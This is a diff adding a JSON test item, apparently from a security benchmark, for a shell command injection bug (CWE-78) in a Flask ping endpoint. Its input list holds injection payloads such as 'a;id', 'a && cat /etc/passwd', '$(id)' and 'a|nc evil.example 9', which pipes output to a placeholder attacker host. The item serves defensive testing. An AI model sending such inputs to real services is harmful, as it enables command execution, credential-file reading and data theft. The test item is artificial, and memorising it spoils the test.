@@ -1,0 +1,11 @@
+{"id": "B005", "kind": "bug", "track": "python",
+ "class": {"cwe": "CWE-78", "level": 1, "shape": "a host name handed to the shell inside a command string"},
+ "twin": "D005",
+ "entry": {"kind": "flask"},
+ "world": {"exec_output": {"ping": "PING ok\n"}},
+ "domain": {"template": {"requests": [{"path": "/ping", "args": {"host": "@@h@@"}}]},
+            "vars": {"h": ["example.com", "10.0.0.1", "", "a;id", "a && cat /etc/passwd", "$(id)", "`id`", "a|nc evil.example 9", "a > /srv/app/static/x", "a b", "-f", "a\nid", "localhost"]}},
+ "witnesses": [
+   {"requests": [{"path": "/ping", "args": {"host": "a;id"}}]},
+   {"requests": [{"path": "/ping", "args": {"host": "$(id)"}}]}
+ ]}
